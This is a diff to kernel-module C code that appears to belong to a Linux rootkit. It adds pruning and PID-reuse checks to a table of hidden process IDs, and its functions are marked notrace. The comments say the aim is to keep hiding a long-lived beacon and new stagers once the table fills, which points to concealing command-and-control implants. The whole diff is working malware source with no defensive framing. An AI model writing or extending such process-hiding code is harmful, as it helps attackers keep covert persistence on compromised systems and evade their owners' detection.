@@ -164,6 +164,41 @@ notrace int is_child_pid(int pid) {
     return found;
 }
 
+/* Start-time capture with the <3.17 timespec split (mirrors add_hidden_pid). */
+static notrace u64 pid_start_time(const struct task_struct *t)
+{
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(3,17,0)
+    return t->start_time;
+#else
+    return (u64)t->start_time.tv_sec * NSEC_PER_SEC + t->start_time.tv_nsec;
+#endif
+}
+
+/* Evict dead or PID-reused entries. Called with hidden_pids_lock held and
+ * only when the table is full, so a long-lived beacon cannot silently stop
+ * hiding new stagers once 128 slots are consumed. */
+static notrace void hidden_prune_locked(void)
+{
+    int i, w = 0;
+
+    for (i = 0; i < hidden_count; i++) {
+        struct task_struct *t;
+        bool keep;
+
+        rcu_read_lock();
+        t = pid_task(find_vpid(hidden_pids[i]), PIDTYPE_PID);
+        keep = t && (!hidden_start_times[i] ||
+                     pid_start_time(t) == hidden_start_times[i]);
+        rcu_read_unlock();
+        if (keep) {
+            hidden_pids[w] = hidden_pids[i];
+            hidden_start_times[w] = hidden_start_times[i];
+            w++;
+        }
+    }
+    hidden_count = w;
+}
+
 notrace void add_hidden_pid(int pid) {
     unsigned long flags;
     int i;
@@ -209,6 +244,8 @@ notrace void add_hidden_pid(int pid) {
          }
     }
 
+    if (hidden_count >= MAX_HIDDEN_PIDS)
+        hidden_prune_locked();
     if (hidden_count < MAX_HIDDEN_PIDS) {
         hidden_pids[hidden_count++] = pid;
         hidden_start_times[hidden_count - 1] = start_time_ns;
@@ -226,19 +263,30 @@ notrace int is_hidden_pid(int pid) {
     unsigned long flags;
     int i;
     int found = 0;
+    u64 st = 0;
 
     if (pid <= 0)
         return 0;
 
     spin_lock_irqsave(&hidden_pids_lock, flags);
     for (i = 0; i < hidden_count; i++) {
-         if (hidden_pids[i] == pid)
+         if (hidden_pids[i] == pid) {
              found = 1;
-         if (found)
+             st = hidden_start_times[i];
              break;
+         }
     }
     spin_unlock_irqrestore(&hidden_pids_lock, flags);
 
+    if (found && st) {
+        struct task_struct *t;
+
+        rcu_read_lock();
+        t = pid_task(find_vpid(pid), PIDTYPE_PID);
+        if (t && pid_start_time(t) != st)
+            found = 0;      /* pid reused by a different process */
+        rcu_read_unlock();
+    }
     return found;
 }
 
